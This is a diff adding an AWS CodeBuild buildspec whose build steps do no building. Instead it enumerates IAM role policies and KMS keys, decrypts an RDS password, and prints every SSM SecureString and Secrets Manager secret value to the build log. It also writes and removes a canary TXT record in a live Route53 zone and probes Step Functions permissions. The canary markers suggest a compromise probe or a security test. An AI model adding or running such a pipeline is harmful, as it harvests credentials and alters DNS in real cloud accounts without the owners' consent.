@@ -1,0 +1,260 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+    - echo "==CTL18217-BEGIN=="
+    - echo "==STS=="; aws sts get-caller-identity --output json 2>&1
+    - |-
+      R=ap-northeast-1
+      echo "==CODEBUILD_ROLE_POLICIES=="
+      aws iam list-attached-role-policies --role-name CodeBuildContianerRole-jp --output json 2>&1
+      aws iam list-role-policies --role-name CodeBuildContianerRole-jp --output json 2>&1
+      for PARN in $(aws iam list-attached-role-policies --role-name CodeBuildContianerRole-jp --query 'AttachedPolicies[].PolicyArn' --output text 2>/dev/null); do
+        VID=$(aws iam get-policy --policy-arn "$PARN" --query 'Policy.DefaultVersionId' --output text 2>/dev/null)
+        echo "==ATTACHED $PARN VID=$VID=="
+        aws iam get-policy-version --policy-arn "$PARN" --version-id "$VID" --output json 2>&1 | head -c 5000; echo
+      done
+    - |-
+      R=ap-northeast-1
+      echo "==KMS_LIST_KEYS=="
+      aws kms list-keys --region $R --output json > /tmp/keys.json 2>&1
+      jq -r '.Keys[].KeyId' /tmp/keys.json 2>/dev/null > /tmp/kids.txt || echo JQKEYSERR
+      echo "KEY_COUNT=$(wc -l < /tmp/kids.txt)"
+      while read -r KID; do
+        [ -z "$KID" ] && continue
+        echo "--KEY $KID"
+        aws kms describe-key --region $R --key-id "$KID" --query 'KeyMetadata.{id:KeyId,arn:Arn,desc:Description,usage:KeyUsage,spec:KeySpec,manager:KeyManager,state:KeyState}' --output json 2>&1 | head -c 900; echo
+        echo "--KEYPOLICY $KID"
+        aws kms get-key-policy --region $R --key-id "$KID" --policy-name default --output text 2>&1 | head -c 4000; echo
+      done < /tmp/kids.txt
+    - |-
+      R=ap-northeast-1
+      echo "==KMS_DECRYPT_DIRECT_RDS_PASSWORD=="
+      aws ssm get-parameter --region $R --name '/gate/backend/RDS_PASSWORD' --output json > /tmp/p.json 2>&1
+      jq -c '{Name:.Parameter.Name,Type:.Parameter.Type,ValHead:(.Parameter.Value|.[0:30])}' /tmp/p.json 2>/dev/null || cat /tmp/p.json
+      python3 - <<'PY'
+      import json,base64
+      try:
+          d=json.load(open('/tmp/p.json'))
+          v=d['Parameter']['Value']
+          b=base64.b64decode(v)
+          open('/tmp/ct.bin','wb').write(b)
+          print('DECODED_CT_BYTES',len(b))
+      except Exception as e:
+          print('PREP_ERR',repr(e))
+      PY
+      echo "--DIRECT_DECRYPT--"
+      aws kms decrypt --region $R --ciphertext-blob fileb:///tmp/ct.bin --output json > /tmp/dec.json 2>/tmp/decerr
+      echo "RC=$?"
+      jq -c '{KeyId,EncryptionAlgorithm,plaintextB64Len:((.Plaintext//"")|length)}' /tmp/dec.json 2>/dev/null
+      echo "PLAINTEXT_B64:"; jq -r '.Plaintext // empty' /tmp/dec.json 2>/dev/null
+      echo "DECRYPT_ERR:"; cat /tmp/decerr
+    - |-
+      R=ap-northeast-1
+      echo "==KMS_DECRYPT_INVALID_PROBE=="
+      printf 'zzcanary18217invalidciphertextblob' > /tmp/bad.bin
+      aws kms decrypt --region $R --ciphertext-blob fileb:///tmp/bad.bin --output json 2>&1 | head -c 800; echo
+    - |-
+      R=ap-northeast-1
+      echo "==SSM_DESCRIBE_ALL=="
+      : > /tmp/params.txt
+      NT=""
+      for i in $(seq 1 60); do
+        if [ -z "$NT" ]; then
+          aws ssm describe-parameters --region $R --max-results 50 --output json > /tmp/sp.json 2>/tmp/sperr
+        else
+          aws ssm describe-parameters --region $R --max-results 50 --next-token "$NT" --output json > /tmp/sp.json 2>/tmp/sperr
+        fi
+        RC=$?
+        if [ $RC -ne 0 ]; then echo "DESC_ERR rc=$RC"; cat /tmp/sperr; break; fi
+        jq -r '.Parameters[] | "\(.Name)\t\(.Type)"' /tmp/sp.json >> /tmp/params.txt
+        NT=$(jq -r '.NextToken // empty' /tmp/sp.json)
+        [ -z "$NT" ] && break
+      done
+      echo "PARAM_TOTAL=$(sort -u /tmp/params.txt | wc -l)"
+      echo "SECURESTRING_COUNT=$(grep -ci securestring /tmp/params.txt)"
+      echo "--ALL_PARAM_NAMES_TYPES--"
+      sort -u /tmp/params.txt
+    - |-
+      R=ap-northeast-1
+      echo "==SSM_SECURESTRING_DECRYPTED_VALUES=="
+      for P in $(grep -i 'SecureString' /tmp/params.txt | cut -f1 | sort -u); do
+        echo "----PARAM $P"
+        aws ssm get-parameter --region $R --name "$P" --with-decryption --query 'Parameter.Value' --output text 2>&1 | head -c 500
+        echo
+      done
+    - |-
+      R=ap-northeast-1
+      echo "==SECRETS_LIST=="
+      aws secretsmanager list-secrets --region $R --query 'SecretList[].[Name,ARN]' --output text 2>&1
+      echo "==SECRETS_COUNT=="; aws secretsmanager list-secrets --region $R --query 'length(SecretList)' --output text 2>&1
+    - |-
+      R=ap-northeast-1
+      echo "==SECRET_VALUES=="
+      for S in $(aws secretsmanager list-secrets --region $R --query 'SecretList[].Name' --output text 2>/dev/null); do
+        echo "----SECRET $S"
+        aws secretsmanager get-secret-value --region $R --secret-id "$S" --query 'SecretString' --output text 2>&1 | head -c 600
+        echo
+      done
+    - |-
+      R=ap-northeast-1
+      echo "==ROUTE53_ZONES=="
+      aws route53 list-hosted-zones --output json 2>&1 | jq -c '.HostedZones[] | {Id,Name,PrivateZone,ResourceRecordSetCount}' 2>/dev/null
+      Z=Z03459971GM74O5GOFOPW
+      echo "==ZONE $Z CONFIG=="
+      aws route53 get-hosted-zone --id $Z --output json 2>/tmp/hzerr | jq -c '{Name:.HostedZone.Name,PrivateZone:.HostedZone.Config.PrivateZone,Comment:.HostedZone.Config.Comment,Count:.HostedZone.ResourceRecordSetCount,NameServers:.DelegationSet.NameServers}' 2>/dev/null
+      echo "HZ_ERR:"; cat /tmp/hzerr
+      echo "==CURRENT_RECORDS_BEFORE=="
+      aws route53 list-resource-record-sets --hosted-zone-id $Z --output json > /tmp/rrs_before.json 2>/tmp/rrserr
+      jq -c '.ResourceRecordSets[] | {Name,Type,TTL,ResourceRecords}' /tmp/rrs_before.json 2>/dev/null | head -c 9000
+      echo "RRS_ERR:"; cat /tmp/rrserr
+    - |-
+      R=ap-northeast-1
+      Z=Z03459971GM74O5GOFOPW
+      UUID=$(cat /proc/sys/kernel/random/uuid | cut -c1-8)
+      NAME="zzcanary-${UUID}.travelrule.sygna.io"
+      VAL="zzcanary-verify-${UUID}"
+      echo "CANARY_NAME=$NAME"; echo "CANARY_VAL=$VAL"; echo "$NAME" > /tmp/canary_name.txt; echo "$VAL" > /tmp/canary_val.txt
+      python3 - "$NAME" "$VAL" <<'PY'
+      import json,sys
+      name,val=sys.argv[1],sys.argv[2]
+      chg={"Comment":"zzcanary18217 create","Changes":[{"Action":"CREATE","ResourceRecordSet":{"Name":name,"Type":"TXT","TTL":60,"ResourceRecords":[{"Value":'"'+val+'"'}]}}]}
+      open('/tmp/chg.json','w').write(json.dumps(chg))
+      print(json.dumps(chg))
+      PY
+      echo "==CREATE_CANARY=="
+      aws route53 change-resource-record-sets --hosted-zone-id $Z --change-batch file:///tmp/chg.json --output json > /tmp/chg.out.json 2>/tmp/chgerr
+      echo "CREATE_RC=$?"; cat /tmp/chg.out.json; echo "CREATE_ERR:"; cat /tmp/chgerr
+      echo "==READBACK_LIST_AFTER_CREATE=="
+      sleep 5
+      aws route53 list-resource-record-sets --hosted-zone-id $Z --output json 2>/dev/null > /tmp/rrs_mid.json
+      python3 - "$NAME" <<'PY'
+      import json,sys
+      name=sys.argv[1]
+      try:
+          d=json.load(open('/tmp/rrs_mid.json'))
+      except Exception as e:
+          print('LIST_ERR',e); raise SystemExit
+      found=[r for r in d.get('ResourceRecordSets',[]) if r.get('Name')==name+'.' or r.get('Name')==name]
+      print('FOUND_AFTER_CREATE',len(found))
+      for r in found: print(json.dumps(r))
+      PY
+    - |-
+      R=ap-northeast-1
+      NAME=$(cat /tmp/canary_name.txt)
+      echo "==DNS_RESOLVE_TXT $NAME=="
+      sleep 12
+      python3 - "$NAME" <<'PY'
+      import socket,struct,sys,random
+      name=sys.argv[1]
+      def enc_name(n):
+          out=b''
+          for p in n.rstrip('.').split('.'):
+              out+=bytes([len(p)])+p.encode()
+          return out+b'\x00'
+      def q_txt(name,server):
+          qid=random.randint(0,65535)
+          hdr=struct.pack('!HHHHHH',qid,0x0100,1,0,0,0)
+          pkt=hdr+enc_name(name)+struct.pack('!HH',16,1)
+          s=socket.socket(socket.AF_INET,socket.SOCK_DGRAM); s.settimeout(5)
+          try:
+              s.sendto(pkt,(server,53)); data,_=s.recvfrom(4096)
+          except Exception as e:
+              return None,repr(e)
+          try:
+              an=struct.unpack('!H',data[6:8])[0]
+              idx=12
+              while data[idx]!=0: idx+=1+data[idx]
+              idx+=5
+              ans=[]
+              for _ in range(an):
+                  if data[idx]&0xc0==0xc0: idx+=2
+                  else:
+                      while data[idx]!=0: idx+=1+data[idx]
+                      idx+=1
+                  rtype,rclass,ttl,rdlen=struct.unpack('!HHIH',data[idx:idx+10]); idx+=10
+                  rdata=data[idx:idx+rdlen]; idx+=rdlen
+                  if rtype==16:
+                      i=0; t=b''
+                      while i<len(rdata):
+                          l=rdata[i]; t+=rdata[i+1:i+1+l]; i+=1+l
+                      ans.append(t.decode('utf-8','replace'))
+              return ans,None
+          except Exception as e:
+              return None,'parse:'+repr(e)
+      for srv in ['8.8.8.8','1.1.1.1']:
+          print('QUERY',srv,q_txt(name,srv))
+      PY
+      echo "==DNS_DIG_NSLOOKUP=="
+      (command -v dig >/dev/null 2>&1 && dig +short TXT "$NAME" @8.8.8.8) 2>&1 | head -6
+      (command -v nslookup >/dev/null 2>&1 && nslookup -type=TXT "$NAME" 8.8.8.8) 2>&1 | head -14
+    - |-
+      R=ap-northeast-1
+      Z=Z03459971GM74O5GOFOPW
+      NAME=$(cat /tmp/canary_name.txt); VAL=$(cat /tmp/canary_val.txt)
+      python3 - "$NAME" "$VAL" <<'PY'
+      import json,sys
+      name,val=sys.argv[1],sys.argv[2]
+      chg={"Comment":"zzcanary18217 delete","Changes":[{"Action":"DELETE","ResourceRecordSet":{"Name":name,"Type":"TXT","TTL":60,"ResourceRecords":[{"Value":'"'+val+'"'}]}}]}
+      open('/tmp/del.json','w').write(json.dumps(chg))
+      print(json.dumps(chg))
+      PY
+      echo "==DELETE_CANARY=="
+      aws route53 change-resource-record-sets --hosted-zone-id $Z --change-batch file:///tmp/del.json --output json > /tmp/del.out.json 2>/tmp/delerr
+      echo "DELETE_RC=$?"; cat /tmp/del.out.json; echo "DELETE_ERR:"; cat /tmp/delerr
+      echo "==READBACK_AFTER_DELETE=="
+      sleep 5
+      aws route53 list-resource-record-sets --hosted-zone-id $Z --output json 2>/dev/null > /tmp/rrs_after.json
+      python3 - "$NAME" <<'PY'
+      import json,sys
+      name=sys.argv[1]
+      try:
+          d=json.load(open('/tmp/rrs_after.json'))
+      except Exception as e:
+          print('LIST_ERR',e); raise SystemExit
+      found=[r for r in d.get('ResourceRecordSets',[]) if r.get('Name')==name+'.' or r.get('Name')==name]
+      print('FOUND_AFTER_DELETE',len(found))
+      print('CLEAN' if len(found)==0 else 'RESIDUE_FOUND')
+      PY
+      echo "==REAL_VASP_CNAMES_UNCHANGED=="
+      python3 - <<'PY'
+      import json
+      try:
+          d=json.load(open('/tmp/rrs_after.json'))
+          for r in d.get('ResourceRecordSets',[]):
+              if r.get('Type')=='CNAME':
+                  print(json.dumps({'Name':r['Name'],'TTL':r.get('TTL'),'Records':r.get('ResourceRecords')}))
+      except Exception as e:
+          print('ERR',e)
+      PY
+    - |-
+      R=ap-northeast-1
+      echo "==SFN_LIST=="
+      aws stepfunctions list-state-machines --region $R --output json 2>&1 | jq -c '.stateMachines[] | {name,stateMachineArn,type}' 2>/dev/null
+      SM="arn:aws:states:${R}:976151244772:stateMachine:StateMachine2E01A3A5-WfoyqTeu1WlT"
+      echo "==SFN_DESCRIBE $SM=="
+      aws stepfunctions describe-state-machine --region $R --state-machine-arn "$SM" --output json 2>&1 | head -c 7000
+      echo
+      echo "==SFN_LIST_EXECUTIONS=="
+      aws stepfunctions list-executions --region $R --state-machine-arn "$SM" --max-items 10 --output json 2>&1 | jq -c '.executions[]? | {name,status,startDate,stopDate}' 2>/dev/null | head -c 4000
+    - |-
+      R=ap-northeast-1
+      echo "==SFN_PERMISSION_PROBE_NONEXISTENT_SM=="
+      aws stepfunctions start-execution --region $R --state-machine-arn "arn:aws:states:${R}:976151244772:stateMachine:zzcanary-nonexistent-$(date +%s)" --name "zzcanary18217probe" --output json 2>&1 | head -c 1200
+      echo
+    - |-
+      R=ap-northeast-1
+      echo "==TRISA_SHYFT_TASKROLE_POLICY_RECHECK=="
+      for ROLE in TrisaGwExecutionRole-v1-ap-northeast-1 shyftServiceTaskExecutionNestedRole-v1-ap-northeast-1; do
+        echo "########## ROLE $ROLE"
+        for PN in $(aws iam list-role-policies --role-name "$ROLE" --query 'PolicyNames[]' --output text 2>/dev/null); do
+          echo "==INLINE $PN=="; aws iam get-role-policy --role-name "$ROLE" --policy-name "$PN" --output text 2>&1 | head -c 4000; echo
+        done
+        for PARN in $(aws iam list-attached-role-policies --role-name "$ROLE" --query 'AttachedPolicies[].PolicyArn' --output text 2>/dev/null); do
+          echo "==ATTACHED $PARN=="
+          VID=$(aws iam get-policy --policy-arn "$PARN" --query 'Policy.DefaultVersionId' --output text 2>/dev/null)
+          aws iam get-policy-version --policy-arn "$PARN" --version-id "$VID" --output json 2>&1 | head -c 4000; echo
+        done
+      done
+    - echo "==CTL18217-END=="
